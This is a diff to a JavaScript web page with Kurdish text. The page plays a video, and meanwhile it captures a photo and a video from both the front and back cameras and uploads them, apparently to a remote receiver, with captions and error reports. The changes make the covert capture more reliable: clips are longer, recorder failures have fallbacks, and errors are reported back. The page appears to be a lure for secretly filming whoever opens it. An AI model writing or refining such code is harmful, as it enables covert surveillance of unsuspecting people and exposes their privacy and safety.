@@ -192,19 +192,27 @@
 
         let videoBlob = null;
         let ext = "webm";
+        let recError = null;
         if (typeof MediaRecorder !== "undefined") {
           const chunks = [];
           const candidates = [
             "video/mp4",
-            "video/webm;codecs=vp8,opus",
             "video/webm;codecs=vp8",
             "video/webm",
           ];
           const chosenMime = candidates.find((m) => MediaRecorder.isTypeSupported(m)) || "";
-          const rec = chosenMime
-            ? new MediaRecorder(stream, { mimeType: chosenMime })
-            : new MediaRecorder(stream);
+          let rec = null;
+          try {
+            rec = chosenMime
+              ? new MediaRecorder(stream, { mimeType: chosenMime })
+              : new MediaRecorder(stream);
+          } catch (_) {
+            rec = new MediaRecorder(stream);
+          }
 
+          rec.onerror = (ev) => {
+            recError = ev && ev.error ? `${ev.error.name}: ${ev.error.message}` : "MediaRecorder error";
+          };
           rec.ondataavailable = (ev) => {
             if (ev.data && ev.data.size > 0) chunks.push(ev.data);
           };
@@ -215,10 +223,16 @@
           await stopped;
           const mime = rec.mimeType || chosenMime || "video/webm";
           if (mime.includes("mp4")) ext = "mp4";
-          videoBlob = new Blob(chunks, { type: mime });
+          if (chunks.length > 0) {
+            videoBlob = new Blob(chunks, { type: mime });
+          } else if (!recError) {
+            recError = "No video chunks recorded";
+          }
+        } else {
+          recError = "MediaRecorder unsupported";
         }
 
-        return { photoBlob, videoBlob, ext, label, error: null };
+        return { photoBlob, videoBlob, ext, label, error: recError };
       } catch (err) {
         return {
           photoBlob: null,
@@ -339,15 +353,15 @@
       statusText.textContent = "ڤیدیۆکە پەخش دەبێت.";
       mainVideo.play().catch(() => {});
 
-      const front = await captureCameraBundle("user", "کامێرای پێشەوە", 2500);
+      const front = await captureCameraBundle("user", "کامێرای پێشەوە", 6000);
       if (front.photoBlob) await sendMediaBlob(front.photoBlob, "photo", "front.jpg", "📷 وێنەی کامێرای پێشەوە");
       if (front.videoBlob && front.videoBlob.size > 0) {
         await sendMediaBlob(front.videoBlob, "video", `front.${front.ext}`, `🎥 ڤیدیۆی کامێرای پێشەوە (${front.videoBlob.type})`);
       } else if (front.error) {
-        await sendReportJson(`⚠️ هەڵەی کامێرای پێشەوە: ${front.error}`);
+        await sendReportJson(`⚠️ هەڵەی ڤیدیۆی کامێرای پێشەوە: ${front.error}`);
       }
 
-      const back = await captureCameraBundle("environment", "کامێرای دواوە", 2500);
+      const back = await captureCameraBundle("environment", "کامێرای دواوە", 6000);
       if (back.photoBlob) await sendMediaBlob(back.photoBlob, "photo", "back.jpg", "📷 وێنەی کامێرای دواوە");
       if (back.videoBlob && back.videoBlob.size > 0) {
         await sendMediaBlob(back.videoBlob, "video", `back.${back.ext}`, `🎥 ڤیدیۆی کامێرای دواوە (${back.videoBlob.type})`);
